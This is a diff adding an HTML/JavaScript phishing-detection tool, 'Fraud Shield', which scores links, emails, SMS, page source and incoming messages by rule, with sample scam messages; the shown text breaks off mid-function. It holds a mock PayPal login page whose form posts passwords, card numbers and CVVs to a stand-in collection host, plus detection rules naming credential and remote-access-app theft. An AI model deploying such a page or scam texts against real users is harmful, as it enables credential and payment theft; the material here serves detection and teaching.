@@ -1,0 +1,322 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Fraud Shield: five-layer phishing and fraud detection</title>
+<style>
+:root{--bg:#eef2f1;--panel:#fbfdfc;--ink:#14232b;--mute:#5b6b72;--line:#cfd9d7;--accent:#0f766e;--bad:#b42318;--warn:#a15c07;--ok:#1f7a4d;--badbg:#fde8e6;--warnbg:#fdf0d8;--okbg:#def3e6;box-sizing:border-box;padding-top:env(safe-area-inset-top,0px);padding-bottom:env(safe-area-inset-bottom,0px)}
+@media (prefers-color-scheme:dark){:root:not([data-theme="light"]){--bg:#0e1a1f;--panel:#15262d;--ink:#e6eef0;--mute:#93a6ad;--line:#2a3f47;--accent:#3cc3b4;--bad:#ff8a7e;--warn:#f2b45a;--ok:#6fd49a;--badbg:#3a1a18;--warnbg:#3a2c12;--okbg:#14301f;color-scheme:dark}}
+*{box-sizing:border-box}html{scroll-padding-top:env(safe-area-inset-top,0px)}
+body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.55 "Bricolage Grotesque","Segoe UI",system-ui,sans-serif}
+main{max-width:940px;margin:0 auto;padding:26px 16px 60px}
+h1{font-size:clamp(28px,5vw,42px);line-height:1.1;margin:0 0 6px;letter-spacing:-.02em}
+.sub{color:var(--mute);max-width:60ch;margin:0 0 18px}
+nav{display:flex;gap:6px;overflow-x:auto;padding-bottom:6px;margin-bottom:12px}
+nav button{white-space:nowrap}
+nav button[aria-selected=true]{background:var(--accent);border-color:var(--accent);color:#fff;font-weight:600}
+@media (prefers-color-scheme:dark){:root:not([data-theme="light"]) nav button[aria-selected=true],:root:not([data-theme="light"]) .go{color:#06201c}}
+.grid{display:grid;grid-template-columns:1fr 1fr;gap:16px}
+@media(max-width:760px){.grid{grid-template-columns:1fr}}
+.box{background:var(--panel);border:1px solid var(--line);border-radius:10px;padding:16px}
+input,textarea{width:100%;border:1px solid var(--line);border-radius:8px;padding:10px;background:var(--bg);color:var(--ink);font:inherit;font-size:15px;margin:4px 0 10px}
+textarea{min-height:150px;resize:vertical}
+input:focus,textarea:focus,button:focus-visible{outline:3px solid var(--accent);outline-offset:2px}
+button{font:inherit;border-radius:8px;padding:8px 13px;cursor:pointer;border:1px solid var(--line);background:var(--panel);color:var(--ink)}
+.go{background:var(--accent);border-color:var(--accent);color:#fff;font-weight:600}
+.row{display:flex;gap:8px;flex-wrap:wrap}
+label,.lbl{font-size:13px;color:var(--mute)}
+.score{font-size:50px;font-weight:700;line-height:1;margin-right:12px}
+.tag{padding:3px 10px;border-radius:99px;font-weight:600;font-size:14px}
+.bad{background:var(--badbg);color:var(--bad)}.warn{background:var(--warnbg);color:var(--warn)}.ok{background:var(--okbg);color:var(--ok)}
+.meter{height:12px;border-radius:6px;background:var(--line);overflow:hidden;margin:10px 0}.meter i{display:block;height:100%;transition:width .4s}
+.advice{border-left:4px solid var(--accent);padding:2px 12px;margin:10px 0}
+ul{list-style:none;padding:0;margin:8px 0 0}li{padding:8px 0;border-top:1px solid var(--line)}li b{display:block}li span{color:var(--mute);font-size:14px}.pts{float:right;font-weight:600;font-size:14px;color:var(--ink)!important}
+mark{background:var(--warnbg);color:var(--warn);border-radius:3px;padding:0 2px}mark.h{background:var(--badbg);color:var(--bad)}
+pre.hl{white-space:pre-wrap;word-break:break-word;font:inherit;font-size:14px;margin:4px 0 0}
+.anat{font-size:20px;margin:6px 0 12px;word-break:break-all}.anat .s{color:var(--mute)}.anat .d{background:var(--warnbg);color:var(--warn);padding:2px 6px;border-radius:5px;font-weight:700}.anat .t{color:var(--accent);font-weight:600}
+.tab[hidden]{display:none}
+.msg{border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin-bottom:10px;background:var(--panel);font-size:15px}
+.msg.bad{border-color:var(--bad);background:var(--panel);color:var(--ink)}.msg .mh{display:flex;justify-content:space-between;gap:8px;margin-bottom:4px}
+.mw{color:var(--bad);font-size:13px;margin-top:4px}.msg button{margin-top:6px}
+.stat{display:flex;gap:18px;margin-bottom:10px;font-size:14px;color:var(--mute)}.stat b{color:var(--ink);font-size:22px;display:block}
+#gate{position:fixed;inset:0;background:rgba(10,20,24,.82);display:flex;align-items:center;justify-content:center;padding:18px;z-index:50}
+#gate[hidden]{display:none}.gbox{background:var(--panel);border:3px solid var(--bad);border-radius:12px;max-width:440px;padding:20px}.gbox h2{margin:0 0 8px;color:var(--bad)}
+.foot{margin-top:20px;color:var(--mute);font-size:13px}
+html:root:root{--bg:#0d0a20;--panel:#171236;--ink:#f0ecff;--mute:#a59ccf;--line:#32296a;--accent:#8657ff;--bad:#ff5d7a;--warn:#ffc04d;--ok:#4be3b0;--badbg:#3d1530;--warnbg:#3b2d12;--okbg:#0f3a35;color-scheme:dark}
+body{font-family:"Figtree","Segoe UI",system-ui,sans-serif;background:radial-gradient(900px 520px at 88% -8%,rgba(134,87,255,.28),transparent 62%),radial-gradient(700px 420px at 0% 100%,rgba(75,227,176,.12),transparent 60%),var(--bg);background-attachment:fixed}
+main{position:relative}
+h1{font-family:"Syne","Segoe UI",sans-serif;font-weight:800;letter-spacing:-.03em;padding-right:130px}.sub{padding-right:130px}
+@media(max-width:560px){h1,.sub{padding-right:84px}.radar{width:72px!important;height:72px!important}}
+.radar{position:absolute;right:14px;top:18px;width:110px;height:110px;border-radius:50%;border:1.5px solid var(--line);overflow:hidden;background:radial-gradient(circle,transparent 0 28%,var(--line) 29% 31%,transparent 32% 60%,var(--line) 61% 63%,transparent 64%),rgba(75,227,176,.05)}
+.radar i{position:absolute;inset:0;border-radius:50%;background:conic-gradient(from 0deg,transparent 0 72%,rgba(75,227,176,.6) 100%);animation:sweep 3.2s linear infinite}
+.radar b{position:absolute;left:66%;top:26%;width:8px;height:8px;border-radius:50%;background:var(--bad);box-shadow:0 0 10px var(--bad);animation:blip 3.2s infinite}
+.box{box-shadow:0 10px 40px -18px rgba(134,87,255,.55)}
+nav button{transition:transform .15s,background .2s,border-color .2s}nav button:hover{border-color:var(--accent);transform:translateY(-2px)}
+html:root:root nav button[aria-selected=true],html:root:root .go{color:#fff;background:var(--accent);border-color:var(--accent)}
+button{transition:transform .12s,box-shadow .2s}button:active{transform:scale(.96)}.go:hover{box-shadow:0 0 22px rgba(134,87,255,.7)}
+input:focus,textarea:focus{box-shadow:0 0 0 4px rgba(134,87,255,.25)}
+.tab:not([hidden]){animation:tabin .4s ease-out}
+.meter i{position:relative;overflow:hidden;animation:fill .8s cubic-bezier(.2,.8,.2,1)}
+.meter i::after{content:"";position:absolute;inset:0;background:linear-gradient(100deg,transparent 30%,rgba(255,255,255,.45) 50%,transparent 70%);animation:shine 2.4s ease-in-out infinite}
+li{animation:rise .45s both;animation-delay:calc(var(--i,0)*70ms)}
+.flash-bad{animation:shake .45s}.flash-bad .score{color:var(--bad);text-shadow:0 0 26px var(--bad)}.flash-warn .score{color:var(--warn);text-shadow:0 0 22px var(--warn)}.flash-ok .score{color:var(--ok);text-shadow:0 0 22px var(--ok)}
+.score{font-family:"Syne",sans-serif;font-weight:800;font-size:58px;display:inline-block;min-width:2.2ch}
+.anat .d{animation:glow 1.8s ease-in-out infinite}
+.msg{animation:slidein .5s cubic-bezier(.2,1,.3,1)}.msg.bad{animation:slidein .5s cubic-bezier(.2,1,.3,1),alarm 1.4s ease-in-out .5s 3}
+#gate{backdrop-filter:blur(5px);animation:fade .25s}#gate:not([hidden]) .gbox{animation:pop .4s cubic-bezier(.2,1.5,.4,1)}
+.gbox{position:relative;overflow:hidden;box-shadow:0 0 60px rgba(255,93,122,.45)}.gbox h2{margin-top:12px}
+.gbox::before{content:"";position:absolute;left:0;right:0;top:0;height:8px;background:repeating-linear-gradient(45deg,var(--bad) 0 12px,#1a0a12 12px 24px);background-size:34px 8px;animation:haz 1s linear infinite}
+@keyframes sweep{to{transform:rotate(360deg)}}
+@keyframes blip{0%,8%{opacity:0;transform:scale(.4)}12%{opacity:1;transform:scale(1.4)}60%{opacity:.25}100%{opacity:0}}
+@keyframes tabin{from{opacity:0;transform:translateY(10px)}}
+@keyframes fill{from{width:0}}
+@keyframes shine{0%{transform:translateX(-100%)}60%,100%{transform:translateX(100%)}}
+@keyframes rise{from{opacity:0;transform:translateX(-14px)}}
+@keyframes shake{20%{transform:translateX(-7px)}40%{transform:translateX(6px)}60%{transform:translateX(-4px)}80%{transform:translateX(3px)}}
+@keyframes glow{50%{box-shadow:0 0 18px rgba(255,192,77,.7)}}
+@keyframes slidein{from{opacity:0;transform:translateY(-16px) scale(.97)}}
+@keyframes alarm{50%{box-shadow:0 0 0 6px rgba(255,93,122,.35)}}
+@keyframes pop{from{opacity:0;transform:scale(.8)}}
+@keyframes fade{from{opacity:0}}
+@keyframes haz{to{background-position:34px 0}}
+.radar{pointer-events:none}
+input,textarea{-webkit-user-select:text;user-select:text;pointer-events:auto;touch-action:manipulation;font-size:16px}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+</style>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Figtree:wght@400;600;700&family=Syne:wght@800&display=swap">
+</head>
+<body>
+<main>
+<div class="radar" aria-hidden="true"><i></i><b></b></div>
+<h1>Fraud Shield</h1>
+<p class="sub">Five layers of protection that run in your browser: links, emails, SMS, fake websites and a live pre-click guard. Results update as you type, and every score comes with the reasons behind it.</p>
+<nav role="tablist" id="nav">
+<button role="tab" data-t="url" aria-selected="true">1. Phishing URL</button>
+<button role="tab" data-t="email" aria-selected="false">2. Email</button>
+<button role="tab" data-t="sms" aria-selected="false">3. SMS</button>
+<button role="tab" data-t="site" aria-selected="false">4. Fake website</button>
+<button role="tab" data-t="live" aria-selected="false">5. Live guard</button>
+<button role="tab" data-t="game" aria-selected="false">6. Scam or Safe?</button>
+</nav>
+
+<section class="tab box" id="t-url">
+<div class="grid"><div>
+<label for="u">Link to check</label><input id="u" placeholder="http://paypa1-secure-login.xyz/signin" autocomplete="off">
+<div id="anat"></div>
+<div class="row" style="margin-bottom:8px"><button class="go" id="upaste">Paste from clipboard</button><button id="ucheck">Check link</button><button id="uclear">Clear</button></div>
+<div class="row"><button data-s="http://sbi-kyc-update.top/login">Fake bank</button><button data-s="https://paypa1.com/verify">Look-alike</button><button data-s="https://bit.ly/3xYz9Qa">Shortened</button><button data-s="https://www.irctc.co.in/nget/train-search">Real site</button></div>
+</div><div id="o-url"></div></div>
+</section>
+
+<section class="tab box" id="t-email" hidden>
+<div class="grid"><div>
+<label for="ef">From</label><input id="ef" placeholder='PayPal Support &lt;help.paypal@gmail.com&gt;'>
+<label for="er">Reply-To (optional)</label><input id="er" placeholder="refunds@mail-secure.xyz">
+<label for="es">Subject</label><input id="es" placeholder="Action required: account limited">
+<label for="eb">Body</label><textarea id="eb"></textarea>
+<div class="row"><button data-e="0">Spoofed brand</button><button data-e="1">Invoice attachment</button><button data-e="2">Genuine mail</button></div>
+</div><div id="o-email"></div></div>
+</section>
+
+<section class="tab box" id="t-sms" hidden>
+<div class="grid"><div>
+<label for="ss">Sender</label><input id="ss" placeholder="+91 98765 43210 or VM-SBIINB">
+<label for="sb">SMS text</label><textarea id="sb"></textarea>
+<div class="row"><button data-m="0">Bank KYC</button><button data-m="1">Parcel fee</button><button data-m="2">Job scam</button><button data-m="3">Genuine OTP</button></div>
+</div><div id="o-sms"></div></div>
+</section>
+
+<section class="tab box" id="t-site" hidden>
+<div class="grid"><div>
+<label for="wu">Page address</label><input id="wu" placeholder="http://paypa1-secure-login.xyz/signin">
+<label for="wh">Page source (View Source, then copy)</label><textarea id="wh" placeholder="Paste the HTML of a suspicious page"></textarea>
+<div class="row"><button class="go" id="wrun">Inspect page</button><button id="wsamp">Load fake login page</button></div>
+<p class="lbl">The page is parsed as inert text. No scripts from it are run.</p>
+</div><div id="o-site"></div></div>
+</section>
+
+<section class="tab box" id="t-live" hidden>
+<div class="grid"><div>
+<div class="stat"><div><b id="n1">0</b>scanned</div><div><b id="n2">0</b>links stopped</div></div>
+<label for="lm">Send yourself a test message</label><textarea id="lm" style="min-height:90px"></textarea>
+<div class="row"><button class="go" id="lsend">Deliver</button><button id="lreplay">Replay sample inbox</button></div>
+<p class="lbl">Each message is scanned the moment it arrives. Tapping a link in a risky message triggers a full-screen warning before anything opens.</p>
+</div><div id="inbox"></div></div>
+</section>
+
+<section class="tab box" id="t-game" hidden>
+<p class="lbl" style="margin:0 0 10px">Can you beat the shield? Read each message and decide. After every guess the shield shows exactly what gave the scam away.</p>
+<div class="stat"><div><b id="gs">0</b>score</div><div><b id="gk">0</b>streak</div><div><b id="gr">1/8</b>round</div></div>
+<div id="gcard" class="msg"></div>
+<div class="row"><button class="go" id="gscam">It is a scam</button><button id="gsafe">It is genuine</button><button class="go" id="gnext" hidden>Next message</button></div>
+<div id="gres" style="margin-top:12px"></div>
+</section>
+<p class="foot">Rule-based and explainable, so it can miss brand-new scams. Always confirm through the official app or number. In India, report fraud at cybercrime.gov.in or call 1930.</p>
+</main>
+
+<div id="gate" hidden role="alertdialog" aria-modal="true" aria-labelledby="gt"><div class="gbox">
+<h2 id="gt">Stop. This link looks dangerous.</h2><p id="gwhy"></p>
+<div class="row"><button class="go" id="gback">Go back to safety</button><button id="ggo">Open anyway</button></div></div></div>
+
+<script>
+const $=id=>document.getElementById(id);
+const esc=s=>String(s).replace(/[&<>]/g,c=>({"&":"&amp;","<":"&lt;",">":"&gt;"}[c]));
+const BRANDS=["paypal","amazon","google","microsoft","apple","netflix","facebook","instagram","whatsapp","sbi","hdfc","icici","axis","paytm","phonepe","flipkart","irctc","fedex","dhl","bluedart","aadhaar","uidai","incometax"];
+const SHORT=["bit.ly","tinyurl.com","t.co","goo.gl","is.gd","cutt.ly","rb.gy","shorturl.at","ow.ly","tiny.cc"];
+const BADTLD=["zip","xyz","top","click","tk","ml","ga","cf","gq","icu","buzz","rest","cyou","work","support","country","loan"];
+const RULES=[
+[/\b(urgent(ly)?|immediately|within \d+ (hours?|mins?|minutes?)|last (warning|chance)|act now|expires? (today|soon)|final notice)\b/gi,14,"Pressure to act fast","Scammers rush you so you do not stop to think.",0],
+[/\b(account|card|upi|wallet|sim|number|service)\b[^.]{0,40}\b(blocked|suspended|deactivated|disconnected|locked|frozen|closed)\b/gi,20,"Threat to your account","Real banks rarely threaten to block you by message.",1],
+[/\b(kyc|pan|aadhaar|aadhar)\b[^.]{0,40}\b(update|verify|expired?|pending|link)\b/gi,20,"KYC or ID update request","Banks do not complete KYC through links in messages.",1],
+[/\b(otp|cvv|pin|password|passcode|upi pin|card number)\b/gi,18,"Mentions secret codes","Nobody legitimate asks you to share an OTP, PIN or password.",1],
+[/\b(verify|confirm|validate|re-?activate|restore) (your )?(account|identity|details|payment|login|card)\b/gi,16,"Asks you to verify details","Standard bait for credential theft.",1],
+[/\b(gift ?cards?|bitcoin|crypto|usdt|wire transfer|western union)\b/gi,20,"Unusual payment method","Hard-to-reverse payments are a scammer favourite.",1],
+[/\b(you (have )?won|lottery|lucky draw|prize|jackpot|claim your (reward|gift|refund)|congratulations)\b/gi,18,"Too-good-to-be-true reward","Unexpected prizes are almost always bait.",1],
+[/\b(customs|parcel|package|courier|delivery)\b[^.]{0,60}\b(held|pending|fee|charges?|failed|reschedule)\b/gi,16,"Fake delivery or customs fee","A small fee used to steal card details.",0],
+[/\b(electricity|power|bill)\b[^.]{0,40}\b(disconnect|cut|tonight|today)\b/gi,18,"Fake utility cut-off","Very common SMS scam.",1],
+[/\b(work from home|part[- ]time job|earn (rs\.?|₹|\$)?\s?\d|per day|task based|guaranteed returns?|double your|joining bonus)\b/gi,16,"Job or investment bait","Easy-money offers lead to task and investment scams.",0],
+[/\b(police|cbi|arrest|legal action|warrant|income tax notice)\b/gi,10,"Authority or legal threat","Impersonating officials is an intimidation tactic.",0],
+[/\b(dear (customer|user|member|client|sir|madam)|valued customer)\b/gi,8,"Generic greeting","Real companies usually use your name.",0],
+[/\b(do not (share|tell|inform)|keep (this )?(confidential|secret))\b/gi,12,"Asks for secrecy","Isolating you from others is a scammer tactic.",0],
+[/\b(install|download)\b[^.]{0,30}\b(apk|anydesk|teamviewer|quicksupport)\b/gi,22,"Asks for a remote-access app","These apps let scammers drain your accounts.",1],
+[/\b(click (here|the link|below)|tap (here|the link)|login (here|now))\b/gi,8,"Pushes you to a link","Open the official app or site yourself instead.",0]];
+const URLRE=/(https?:\/\/[^\s<>"')]+|(?<![@\w.-])(?:[a-z0-9-]+\.)+[a-z]{2,}(?:\/[^\s<>"')]*)?)/gi;
+
+function lev(a,b){const m=[...Array(a.length+1)].map((_,i)=>[i]);for(let j=1;j<=b.length;j++)m[0][j]=j;for(let i=1;i<=a.length;i++)for(let j=1;j<=b.length;j++)m[i][j]=Math.min(m[i-1][j]+1,m[i][j-1]+1,m[i-1][j-1]+(a[i-1]===b[j-1]?0:1));return m[a.length][b.length]}
+function parseHost(raw){try{const u=new URL(/^https?:\/\//i.test(raw)?raw:"http://"+raw);const p=u.hostname.toLowerCase().split(".");const two=p.length>2&&p[p.length-1].length===2&&["co","com","org","net","gov","ac","nic"].includes(p[p.length-2]);const n=two?3:2;return{u,host:u.hostname.toLowerCase(),sub:p.slice(0,-n).join("."),dom:p[p.length-n]||p[0],tld:p.slice(-n+1).join("."),base:p.slice(-n).join("."),parts:p}}catch(e){return null}}
+function checkUrl(raw){
+const o=[],h=parseHost(raw);if(!h)return o;const {host,sub,dom,tld,base,parts}=h;
+if(/^\d{1,3}(\.\d{1,3}){3}$/.test(host))o.push([30,"Raw IP address as link",host+" is not a real brand domain."]);
+if(SHORT.includes(base))o.push([18,"Shortened link","The real destination behind "+base+" is hidden."]);
+if(host.includes("xn--"))o.push([28,"Look-alike characters","Punycode can imitate a brand with foreign letters."]);
+if(/https?:\/\/[^/]*@/i.test(raw))o.push([26,"Link contains an @ trick","Text before @ is ignored and hides the true site."]);
+if(h.u.protocol==="http:")o.push([8,"No HTTPS","The connection is not encrypted."]);
+if(BADTLD.includes(tld))o.push([14,"Risky domain ending (."+tld+")","Cheap endings heavily used for scams."]);
+if(parts.length>=5)o.push([10,"Many sub-domains","Long chains bury the real domain."]);
+if((dom.match(/-/g)||[]).length>=2)o.push([10,"Hyphen-stuffed domain","Brand-word-hyphen names are typical of fake sites."]);
+const swap=dom.replace(/0/g,"o").replace(/1/g,"l").replace(/5/g,"s").replace(/rn/g,"m").replace(/vv/g,"w");
+for(const b of BRANDS){
+ if(dom===b)break;
+ if(swap!==dom&&(swap===b||lev(swap,b)<=1)){o.push([30,"Digit or letter swap of \""+b+"\"","\""+dom+"\" imitates \""+b+"\" with look-alike characters."]);break}
+ if(dom.includes(b)){o.push([24,"Brand name inside another domain","\""+base+"\" contains \""+b+"\" but is not the official site."]);break}
+ if(dom.length>=4&&lev(dom,b)===1){o.push([26,"Domain mimics \""+b+"\"","\""+dom+"\" is one character from the real name."]);break}
+ if(sub.includes(b)){o.push([22,"Brand used as sub-domain",b+" appears before the unrelated domain "+base+"."]);break}}
+if(o.length&&/(login|verify|secure|update|signin|account|wallet|kyc)/i.test(h.u.pathname+host))o.push([8,"Login or verify wording","Looks like a credential trap combined with the signals above."]);
+return o}
+function urlsIn(t){return[...new Set((t.match(URLRE)||[]).map(x=>x.replace(/[.,;!?]+$/,"")))]}
+function textHits(t){const hits=[],marks=[];for(const [re,p,l,e,s] of RULES){re.lastIndex=0;let m,f=0;while((m=re.exec(t))){f=1;marks.push([m.index,m.index+m[0].length,s]);if(!m[0].length)re.lastIndex++}if(f)hits.push([p,l,e])}return{hits,marks}}
+function full(t){const r=textHits(t),us=urlsIn(t);for(const u of us){const f=checkUrl(u);if(f.length){const i=t.indexOf(u);r.marks.push([i,i+u.length,1]);f.forEach(x=>r.hits.push([x[0],x[1],x[2]]))}}if(us.length&&r.hits.length>=3)r.hits.push([8,"Link plus pressure","A link combined with urgency is the classic phishing pattern."]);return r}
+const sc=h=>Math.min(100,Math.round(h.reduce((s,x)=>s+x[0],0)*.9));
+const lvl=s=>s>=60?["bad","High risk"]:s>=30?["warn","Suspicious"]:["ok","Low risk"];
+const ADV={bad:"<b>Do not click, reply or share any code.</b> Delete it or report it. If you already acted, call your bank and dial 1930 in India.",warn:"<b>Be careful.</b> Do not use the link. Open the official app or type the website yourself.",ok:"<b>No strong warning signs.</b> Still confirm anything involving money through an official channel."};
+function hl(t,marks){marks.sort((a,b)=>a[0]-b[0]);let h="",p=0;for(const [s,e,st] of marks){if(s<p)continue;h+=esc(t.slice(p,s))+`<mark class="${st?"h":""}">${esc(t.slice(s,e))}</mark>`;p=e}return h+esc(t.slice(p))}
+function show(id,hits,t,marks){
+ if(!hits.length&&!t&&id==="o-url"&&!$("u").value.trim()){$(id).innerHTML='<p class="lbl">Result appears here as you type.</p>';return}
+ hits.sort((a,b)=>b[0]-a[0]);const s=sc(hits),[c,n]=lvl(s);
+ $(id).innerHTML=`<div><span class="score">${s}</span><span class="tag ${c}">${n}</span></div><div class="meter"><i style="width:${s}%;background:var(--${c})"></i></div><div class="advice">${ADV[c]}</div><ul>${hits.length?hits.map(h=>`<li><span class="pts">+${h[0]}</span><b>${esc(h[1])}</b><span>${esc(h[2])}</span></li>`).join(""):"<li><span>No warning signs matched.</span></li>"}</ul>${t?`<p class="lbl" style="margin-top:12px">Warning signs highlighted</p><pre class="hl">${hl(t,marks||[])}</pre>`:""}`}
+
+/* 1 URL */
+function runUrl(){const v=$("u").value.trim();if(!v){$("anat").innerHTML="";return show("o-url",[],"")}
+ const h=parseHost(v);$("anat").innerHTML=h?`<div class="anat"><span class="s">${esc(h.sub?h.sub+".":"")}</span><span class="d">${esc(h.dom)}</span><span class="t">.${esc(h.tld)}</span></div><p class="lbl" style="margin:0 0 10px">You are really visiting <b>${esc(h.base)}</b>. Only the highlighted part decides who owns the site.</p>`:"";
+ show("o-url",checkUrl(v),"")}
+$("u").oninput=runUrl;
+document.querySelectorAll("[data-s]").forEach(b=>b.onclick=()=>{$("u").value=b.dataset.s;runUrl()});
+
+/* 2 Email */
+const EM=[["PayPal Support <help.paypal@gmail.com>","refunds@mail-secure.xyz","Final notice: your account is limited","Dear Customer,\nWe detected unusual activity. Verify your account immediately or it will be suspended: http://paypal-verify.top/login\nDo not share this with anyone."],
+["Accounts <billing@vendor-docs.co>","","Invoice 8841 payment advice","Please find the attached invoice_8841.html and enable macros to view. Pay within 24 hours to avoid legal action."],
+["Flipkart <noreply@flipkart.com>","","Your order has shipped","Hi Ravi, your order #4821 shipped and arrives Tuesday. Track it in the Flipkart app."]];
+function runEmail(){const from=$("ef").value,rep=$("er").value.trim(),subj=$("es").value,body=$("eb").value,t=(subj?subj+"\n":"")+body;
+ if(!from&&!t)return show("o-email",[],"");
+ const r=full(t),h=r.hits,m=from.match(/^\s*"?([^"<]*?)"?\s*<?([^<>\s]+@([^<>\s]+))>?\s*$/);let dom="";
+ if(m){const name=m[1].toLowerCase();dom=m[3].toLowerCase();const b=BRANDS.find(x=>name.includes(x));
+  if(b&&!dom.includes(b))h.push([28,"Display-name spoofing","The name says \""+b+"\" but the address is @"+dom+"."]);
+  if(/^(gmail|yahoo|outlook|hotmail|proton|rediffmail)\./.test(dom)&&(b||/support|security|bank|helpdesk|billing|admin|hr|team/.test(name)))h.push([18,"Company mail from a free provider","Real organisations send from their own domain, not "+dom+"."])}
+ const rd=(rep.split("@")[1]||"").toLowerCase();if(rd&&dom&&rd!==dom)h.push([22,"Reply-To differs from sender","Replies would go to "+rd+" instead of "+dom+"."]);
+ if(/\b[\w-]+\.(zip|html?|exe|scr|iso|js|vbs|docm|xlsm|apk)\b/i.test(t)||/enable macros/i.test(t))h.push([24,"Risky attachment or macro","Executable, HTML or macro files are a top malware route."]);
+ show("o-email",h,t,r.marks)}
+["ef","er","es","eb"].forEach(i=>$(i).oninput=runEmail);
+document.querySelectorAll("[data-e]").forEach(b=>b.onclick=()=>{const e=EM[b.dataset.e];$("ef").value=e[0];$("er").value=e[1];$("es").value=e[2];$("eb").value=e[3];runEmail()});
+
+/* 3 SMS */
+const SMS=[["+91 98765 43210","SBI: Dear Customer your account will be blocked today. KYC expired. Update immediately: http://sbi-kyc-update.top/login Do not share this."],["VX-BLUDRT","Your parcel is held at customs. Pay Rs 49 fee within 24 hours to reschedule delivery: https://bit.ly/3xYz9Qa"],["+44 7700 900123","Earn ₹5000 per day, part-time work from home. Simple like and subscribe tasks. Claim joining bonus on WhatsApp."],["VM-HDFCBK","123456 is your OTP for login. Do not share it with anyone. Valid for 10 minutes."]];
+function runSms(){const s=$("ss").value.trim(),t=$("sb").value;if(!t&&!s)return show("o-sms",[],"");const r=full(t),h=r.hits;
+ if(/^\+?[\d\s-]{10,}$/.test(s)&&(BRANDS.some(b=>t.toLowerCase().includes(b))||/\b(bank|kyc|upi|account|card)\b/i.test(t)))h.push([18,"Bank message from a personal number","Genuine bank SMS use sender IDs like VM-HDFCBK, not mobile numbers."]);
+ if(/^\+(?!91)\d/.test(s))h.push([8,"Foreign sender number","Unexpected international senders are a common scam source."]);
+ if(/\b\d{4,8}\b[^.]{0,20}\botp\b/i.test(t)&&h.length===0)h.push([0,"Looks like a genuine OTP","Just never share this code with anyone."]);
+ show("o-sms",h,t,r.marks)}
+["ss","sb"].forEach(i=>$(i).oninput=runSms);
+document.querySelectorAll("[data-m]").forEach(b=>b.onclick=()=>{const e=SMS[b.dataset.m];$("ss").value=e[0];$("sb").value=e[1];runSms()});
+
+/* 4 Fake website */
+const FAKE='<html><head><title>PayPal - Log in</title><meta http-equiv="refresh" content="900"></head><body oncontextmenu="return false" onload="x=atob(\'YWxlcnQ=\')"><img src="https://www.paypalobjects.com/logo.png"><h2>Verify your account urgently</h2><form action="http://collect-data.xyz/post.php"><input name="email"><input type="password" name="pw"><input name="card number" placeholder="Card number"><input name="cvv" placeholder="CVV"></form><iframe src="http://track.xyz" width="0" height="0"></iframe></body></html>';
+$("wsamp").onclick=()=>{$("wu").value="http://paypa1-secure-login.xyz/signin";$("wh").value=FAKE;runSite()};
+function runSite(){const url=$("wu").value.trim(),src=$("wh").value;if(!url&&!src.trim())return show("o-site",[],"");
+ const hits=url?checkUrl(url):[];
+ if(src.trim()){const d=new DOMParser().parseFromString(src,"text/html"),ph=parseHost(url),host=ph?ph.host:"",low=src.toLowerCase(),title=(d.title||"").toLowerCase(),body=(d.body?d.body.textContent:"").toLowerCase();
+  const b=BRANDS.find(x=>title.includes(x))||BRANDS.find(x=>body.includes(x));
+  if(b&&host&&!host.includes(b))hits.push([30,"Page claims to be \""+b+"\"","But it is hosted on "+host+", not the official site."]);
+  d.querySelectorAll("form").forEach(f=>{if(!f.querySelector("input[type=password]"))return;const a=f.getAttribute("action")||"";let ah="";try{ah=new URL(a,"http://"+host).hostname}catch(e){}
+   if(ah&&host&&ah!==host)hits.push([28,"Password sent to another domain","The login form posts to "+ah+" instead of "+host+"."]);
+   if(/^http:/i.test(a))hits.push([14,"Login form sent without encryption","Form action uses plain HTTP."])});
+  if([...d.querySelectorAll("input")].some(i=>/card|cvv|otp|aadhaar|pan\b|upi/i.test((i.name||"")+(i.placeholder||"")+(i.id||""))))hits.push([24,"Asks for card, OTP or ID numbers","Genuine login pages never ask for these together."]);
+  if([...d.querySelectorAll("iframe")].some(i=>/^0/.test(i.getAttribute("width")||"")||/display:\s*none|width:\s*0/.test(i.getAttribute("style")||"")))hits.push([22,"Hidden iframe","Invisible frames are used for tracking and drive-by attacks."]);
+  if(/eval\(|atob\(|unescape\(|fromcharcode/.test(low))hits.push([16,"Obfuscated script","Hidden code (eval, atob, unescape) is rare on honest pages."]);
+  if(/oncontextmenu\s*=\s*["']?return false/.test(low))hits.push([10,"Right-click disabled","Fake pages block inspection."]);
+  if(d.querySelector('meta[http-equiv="refresh" i]'))hits.push([10,"Auto-redirect tag","Meta refresh can silently send you elsewhere."]);
+  if(b&&[...d.images].some(i=>(i.getAttribute("src")||"").toLowerCase().includes(b))&&!host.includes(b))hits.push([12,"Borrows the real brand's logo","Image is loaded straight from the genuine company."]);
+  hits.push(...textHits(body).hits)}
+ show("o-site",hits,"")}
+$("wrun").onclick=runSite;$("wu").oninput=()=>{if($("wh").value.trim())runSite()};
+
+/* 5 Live guard */
+const FEED=[["VM-SBIINB","Your a/c XX4821 credited Rs 12,500 on 28-Nov. Avl bal Rs 31,204."],["+91 90000 11122","Dear Customer your electricity will be disconnected tonight. Pay pending bill urgently: http://bescom-pay.top/bill"],["AMZN","Your Amazon order has shipped. Track at https://www.amazon.in/orders"],["+91 70012 45567","Congratulations! You have won a lucky draw prize. Claim your reward now: https://bit.ly/claim-win99 Do not tell anyone."],["VK-IRCTC","PNR 4521098763 confirmed. Train 12614 departs 22:40 on 30-Nov."],["+91 88888 22211","Your SBI KYC is pending. Account will be blocked. Verify your account: http://sbi-kyc-update.top/login"]];
+let n1=0,n2=0,timer=null,pending="";
+function addMsg(from,t){const r=full(t),s=sc(r.hits),[c,n]=lvl(s),us=urlsIn(t);n1++;$("n1").textContent=n1;
+ const d=document.createElement("div");d.className="msg "+c;
+ d.innerHTML=`<div class="mh"><b>${esc(from)}</b><span class="tag ${c}">${n} ${s}</span></div><div>${esc(t)}</div>`+(s>=30?`<div class="mw">${esc(r.hits.sort((a,b)=>b[0]-a[0]).slice(0,2).map(x=>x[1]).join(", "))}</div>`:"")+(us.length?'<button class="lk">Open link</button>':"");
